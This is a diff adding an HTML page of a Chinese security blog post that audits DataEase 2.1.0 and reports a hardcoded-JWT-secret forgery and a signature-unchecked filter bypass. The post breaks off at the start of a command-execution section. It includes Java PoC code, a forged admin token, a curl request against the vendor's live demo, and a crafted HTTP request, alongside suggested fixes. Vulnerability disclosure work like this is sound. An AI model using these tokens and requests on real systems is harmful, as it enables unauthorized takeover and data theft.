@@ -1,0 +1,817 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="**found by：unam4  、SpringKill ** https:&#x2F;&#x2F;github.com&#x2F;unam4 https:&#x2F;&#x2F;github.com&#x2F;springkill 请为下面4 个问题分配cve，这对我们非常重要。 0x01 Jwt 伪造代码分析io.dataease.substitute.permissions.login.SubstituleLoginServer 123456789">
+<meta property="og:type" content="article">
+<meta property="og:title" content="dataease-2.1.0 代码审计">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="**found by：unam4  、SpringKill ** https:&#x2F;&#x2F;github.com&#x2F;unam4 https:&#x2F;&#x2F;github.com&#x2F;springkill 请为下面4 个问题分配cve，这对我们非常重要。 0x01 Jwt 伪造代码分析io.dataease.substitute.permissions.login.SubstituleLoginServer 123456789">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921022235530.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921022517272.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024616663.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024630809.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024651031.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921025331862.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130320872.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130338224.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130635253.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130410307.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130503330.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130808761.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923132032746.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131645470.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131721407.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131752588.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162328730.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162406273.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162515451.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927163919812.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927163935850.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927164019483.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927164822053.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152348970.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152415482.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152437301.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152553543.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152820766.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921152935295.png">
+<meta property="article:published_time" content="2025-11-30T16:55:19.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:55:36.883Z">
+<meta property="article:author" content="unam4">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921022235530.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>dataease-2.1.0 代码审计 - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="dataease-2.1.0 代码审计"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:55" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          525 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          5 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">dataease-2.1.0 代码审计</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <p>**found by：unam4 、SpringKill **</p>
+<p><a target="_blank" rel="noopener" href="https://github.com/unam4">https://github.com/unam4</a></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/springkill">https://github.com/springkill</a></p>
+<p>请为下面4 个问题分配cve，这对我们非常重要。</p>
+<h2 id="0x01-Jwt-伪造"><a href="#0x01-Jwt-伪造" class="headerlink" title="0x01 Jwt 伪造"></a>0x01 Jwt 伪造</h2><h3 id="代码分析"><a href="#代码分析" class="headerlink" title="代码分析"></a>代码分析</h3><p>io.dataease.substitute.permissions.login.SubstituleLoginServer</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">SubstituleLoginServer</span> &#123;<br><br>    <span class="hljs-meta">@PostMapping(&quot;/login/localLogin&quot;)</span><br>    <span class="hljs-keyword">public</span> <span class="hljs-type">TokenVO</span> <span class="hljs-title function_">localLogin</span><span class="hljs-params">(PwdLoginDTO dto)</span> &#123;<br>        <span class="hljs-type">TokenUserBO</span> <span class="hljs-variable">tokenUserBO</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TokenUserBO</span>();<br>        tokenUserBO.setUserId(<span class="hljs-number">1L</span>);<br>        tokenUserBO.setDefaultOid(<span class="hljs-number">1L</span>);<br>        <span class="hljs-type">String</span> <span class="hljs-variable">md5Pwd</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;83d923c9f1d8fcaa46cae0ed2aaa81b5&quot;</span>;<br>        <span class="hljs-keyword">return</span> generate(tokenUserBO, md5Pwd);<br>    &#125;<br><br><br>    <span class="hljs-meta">@GetMapping(&quot;/logout&quot;)</span><br>    <span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">logout</span><span class="hljs-params">()</span> &#123;<br>        LogUtil.info(<span class="hljs-string">&quot;substitule logout&quot;</span>);<br>    &#125;<br><br>    <span class="hljs-keyword">private</span> <span class="hljs-type">TokenVO</span> <span class="hljs-title function_">generate</span><span class="hljs-params">(TokenUserBO bo, String secret)</span> &#123;<br>        <span class="hljs-type">Algorithm</span> <span class="hljs-variable">algorithm</span> <span class="hljs-operator">=</span> Algorithm.HMAC256(secret);<br>        <span class="hljs-type">Long</span> <span class="hljs-variable">userId</span> <span class="hljs-operator">=</span> bo.getUserId();<br>        <span class="hljs-type">Long</span> <span class="hljs-variable">defaultOid</span> <span class="hljs-operator">=</span> bo.getDefaultOid();<br>        JWTCreator.<span class="hljs-type">Builder</span> <span class="hljs-variable">builder</span> <span class="hljs-operator">=</span> JWT.create();<br>        builder.withClaim(<span class="hljs-string">&quot;uid&quot;</span>, userId).withClaim(<span class="hljs-string">&quot;oid&quot;</span>, defaultOid);<br>        <span class="hljs-type">String</span> <span class="hljs-variable">token</span> <span class="hljs-operator">=</span> builder.sign(algorithm);<br>        <span class="hljs-keyword">return</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TokenVO</span>(token, <span class="hljs-number">0L</span>);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这里直接把jwt的secret 硬编码在代码里面，而且uid，和oid写死了。</p>
+<p>也就是攻击者可以直随便伪造jwt接管服务。</p>
+<h3 id="poc"><a href="#poc" class="headerlink" title="poc"></a>poc</h3><figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">package</span> io.dataease;<br><br><span class="hljs-keyword">import</span> com.auth0.jwt.JWT;<br><span class="hljs-keyword">import</span> com.auth0.jwt.JWTCreator;<br><span class="hljs-keyword">import</span> com.auth0.jwt.algorithms.Algorithm;<br><span class="hljs-keyword">import</span> io.dataease.api.permissions.login.api.LoginApi;<br><span class="hljs-keyword">import</span> io.dataease.auth.vo.TokenVO;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">jwt</span> &#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> &#123;<br>        <span class="hljs-comment">// 设置密钥</span><br>        <span class="hljs-type">String</span> <span class="hljs-variable">secret</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;83d923c9f1d8fcaa46cae0ed2aaa81b5&quot;</span>;<br>        <span class="hljs-type">Algorithm</span> <span class="hljs-variable">algorithm</span> <span class="hljs-operator">=</span> Algorithm.HMAC256(secret);<br><br>        <span class="hljs-comment">// 设置用户ID和默认OID</span><br>        <span class="hljs-type">Long</span> <span class="hljs-variable">userId</span> <span class="hljs-operator">=</span> <span class="hljs-number">1L</span>;<br>        <span class="hljs-type">Long</span> <span class="hljs-variable">defaultOid</span> <span class="hljs-operator">=</span> <span class="hljs-number">1L</span>;<br><br>        <span class="hljs-comment">// 创建 JWT 构建器并添加声明</span><br>        JWTCreator.<span class="hljs-type">Builder</span> <span class="hljs-variable">builder</span> <span class="hljs-operator">=</span> JWT.create();<br>        builder.withClaim(<span class="hljs-string">&quot;uid&quot;</span>, <span class="hljs-number">1</span>).withClaim(<span class="hljs-string">&quot;oid&quot;</span>, <span class="hljs-number">1</span>).withClaim(<span class="hljs-string">&quot;exp&quot;</span>,<span class="hljs-number">99999999999L</span>);<br><br>        <span class="hljs-comment">// 生成 JWT</span><br>        <span class="hljs-type">String</span> <span class="hljs-variable">token</span> <span class="hljs-operator">=</span> builder.sign(algorithm);<br><br>        <span class="hljs-comment">// 输出生成的 JWT</span><br>        System.out.println(<span class="hljs-string">&quot;X-DE-TOKEN: &quot;</span>+token);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921022235530.png" srcset="/img/loading.gif" lazyload alt="image-20240921022235530"></p>
+<p>生成的jwt</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs java">X-DE-TOKEN: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjo5OTk5OTk5OTk5OX0.okytUClKBAHbww_C3ZZTINTUtbQSSE9ILJwhbIBr_cY<br></code></pre></td></tr></table></figure>
+
+<h3 id="验证"><a href="#验证" class="headerlink" title="验证"></a>验证</h3><p>这里直接使用官网demo做演示，</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs shell">curl &#x27;https://demo.dataease.cn/de2api/datasource/hidePw/985188400292302848&#x27; \<br>  -H &#x27;Accept: application/json, text/plain, */*&#x27; \<br>  -H &#x27;Accept-Language: zh-CN&#x27; \<br>  -H &#x27;X-DE-TOKEN: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjo5OTk5OTk5OTk5OX0.okytUClKBAHbww_C3ZZTINTUtbQSSE9ILJwhbIBr_cY&#x27;   <br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921022517272.png" srcset="/img/loading.gif" lazyload alt="image-20240921022517272"></p>
+<p>直接获取官网demo的数据库配置。</p>
+<p>也就是我登陆的时候随便填写，把登陆接口的数据返回包修改若下，即可进入系统</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs http">&#123;&quot;code&quot;:0,&quot;msg&quot;:null,&quot;data&quot;:&#123;&quot;token&quot;:&quot;eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjo5OTk5OTk5OTk5OX0.okytUClKBAHbww_C3ZZTINTUtbQSSE9ILJwhbIBr_cY&quot;,&quot;exp&quot;:99999999999&#125;&#125;<br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024616663.png" srcset="/img/loading.gif" lazyload alt="image-20240921024616663"></p>
+<p>随便填写</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024630809.png" srcset="/img/loading.gif" lazyload alt="image-20240921024630809"></p>
+<p>拦截返回包改为生成的</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921024651031.png" srcset="/img/loading.gif" lazyload alt="image-20240921024651031"></p>
+<p>修改后放包</p>
+<p><a target="_blank" rel="noopener" href="https://demo.dataease.cn/#/login?redirect=/workbranch/index">https://demo.dataease.cn/#/login?redirect=/workbranch/index</a></p>
+<p>由于抓包很卡，刷新后，进入系统。</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240921025331862.png" srcset="/img/loading.gif" lazyload alt="image-20240921025331862"></p>
+<h3 id="修复"><a href="#修复" class="headerlink" title="修复"></a>修复</h3><p>​ jwt密钥不要硬编码在代码里，写在application.yml, 采用动态生成jwt密钥。 或者置空，提示用户自动填写。</p>
+<h2 id="0x02-filter-绕过"><a href="#0x02-filter-绕过" class="headerlink" title="0x02 filter 绕过"></a>0x02 filter 绕过</h2><p><strong>注意和jwt伪造不是一个漏洞</strong></p>
+<h3 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h3><p>io.dataease.auth.filter.TokenFilter</p>
+<p>io.dataease.auth.filter.TokenFilter#doFilter</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130320872.png" srcset="/img/loading.gif" lazyload alt="image-20240923130320872"></p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130338224.png" srcset="/img/loading.gif" lazyload alt="image-20240923130338224"></p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130635253.png" srcset="/img/loading.gif" lazyload alt="image-20240923130635253"></p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130410307.png" srcset="/img/loading.gif" lazyload alt="image-20240923130410307"></p>
+<p>从head里面获取X-DE-TOKEN，或者X-DE-LINK-TOKEN字段</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130503330.png" srcset="/img/loading.gif" lazyload alt="image-20240923130503330"></p>
+<p>io.dataease.utils.TokenUtils#userBOByToken</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923130808761.png" srcset="/img/loading.gif" lazyload alt="image-20240923130808761"></p>
+<p>直接直接队jwt进行decode，并获取uid，oid，没有进行验证签名，也没验证时间戳，导致可绕过filter检测，访问后台api。</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923132032746.png" srcset="/img/loading.gif" lazyload alt="image-20240923132032746"></p>
+<p>修改后的jwt，没校验签名，可以直接解码成功。绕过filter。</p>
+<h3 id="复现"><a href="#复现" class="headerlink" title="复现"></a>复现</h3><p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131645470.png" srcset="/img/loading.gif" lazyload alt="image-20240923131645470"></p>
+<p>正常的jwt</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131721407.png" srcset="/img/loading.gif" lazyload alt="image-20240923131721407"></p>
+<p>修改jwt第二段的</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240923131752588.png" srcset="/img/loading.gif" lazyload alt="image-20240923131752588"></p>
+<p>使用修改后的第二段替换，可以看见没有修改第三段的签名信息，还是可以反问</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/de2api/engine/getEngine</span>  <span class="hljs-string">HTTP/1.1</span><br><span class="hljs-string">Host:</span> 10.211.55.14:8100<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br>out_auth_platform: default<br><span class="hljs-attribute">X-DE-TOKEN</span><span class="hljs-punctuation">: </span>eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjEsIm9pZCI6MSwiZXhwIjoxfQ.5ucGCcq8U0IZXxMs_CuaDpbqdRbDaKUCal9lPmZIF0Q<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://10.211.55.14:8100/<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br></code></pre></td></tr></table></figure>
+
+<h3 id="修复方案"><a href="#修复方案" class="headerlink" title="修复方案"></a>修复方案</h3><p>​ filter验证jwt时，采用验证第三段签名形式。</p>
+<h2 id="0x03-命令执行漏洞"><a href="#0x03-命令执行漏洞" class="headerlink" title="0x03 命令执行漏洞"></a>0x03 命令执行漏洞</h2><p>io.dataease.api.ds.DatasourceApi#getSchema</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162328730.png" srcset="/img/loading.gif" lazyload alt="image-20240927162328730"></p>
+<p>io.dataease.datasource.server.DatasourceServer#getSchema</p>
+<p><img src="/2025/12/01/dataease-2-1-0-%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/image-20240927162406273.png" srcset="/img/loading.gif" lazyload alt="image-20240927162406273"></p>
+<p>根据闯入的数据库类型得到Provider</p>
+<p>io.dataease.datasource.provider.CalciteProvider#getSchema</p>
